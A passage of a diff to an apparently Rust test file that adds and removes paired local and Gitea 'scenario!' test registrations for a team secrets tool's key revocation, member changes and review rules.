-    a_members_new_device_gets_its_keys_from_an_admin_on_gitea
-);
-scenario!(
-    a_revoke_list_that_failed_is_written_next_round,
-    a_revoke_list_that_failed_is_written_next_round_on_gitea
-);
-scenario!(
-    two_admins_write_one_revoke_list_at_once,
-    two_admins_write_one_revoke_list_at_once_on_gitea
-);
-scenario!(
-    a_device_that_never_held_a_key_gets_no_list,
-    a_device_that_never_held_a_key_gets_no_list_on_gitea
-);
-scenario!(
-    an_admin_lists_a_members_own_device_revoke,
-    an_admin_lists_a_members_own_device_revoke_on_gitea
+    a_members_own_device_revoke_writes_its_list,
+    a_members_own_device_revoke_writes_its_list_on_gitea
 );
 scenario!(
     a_removal_lists_credentials_every_member_sees_until_rotated,
@@ -6347,10 +3514,6 @@ scenario!(
 scenario!(
     first_secret_confirm_names_from_teamview,
     first_secret_confirm_names_from_teamview_on_gitea
-);
-scenario!(
-    forged_manifest_names_no_one_in_confirm,
-    forged_manifest_names_no_one_in_confirm_on_gitea
 );
 scenario!(
     a_reencrypted_waiting_change_still_waits,
@@ -6373,14 +3536,18 @@ scenario!(
     a_revoke_is_refused_while_a_change_waits_on_gitea
 );
 scenario!(
-    the_verifier_refuses_a_members_rules_change,
-    the_verifier_refuses_a_members_rules_change_on_gitea
-);
-scenario!(
-    waiting_for_review_still_lists_and_sends_own_changes,
-    waiting_for_review_still_lists_and_sends_own_changes_on_gitea
-);
-scenario!(
     a_hopkeel_change_adding_a_secret_waits,
     a_hopkeel_change_adding_a_secret_waits_on_gitea
+);
+scenario!(
+    member_change_applies_without_review,
+    member_change_applies_without_review_on_gitea
+);
+scenario!(
+    non_member_change_is_refused_and_said,
+    non_member_change_is_refused_and_said_on_gitea
+);
+scenario!(
+    old_role_vault_opens_read_only_with_the_reason,
+    old_role_vault_opens_read_only_with_the_reason_on_gitea
 );
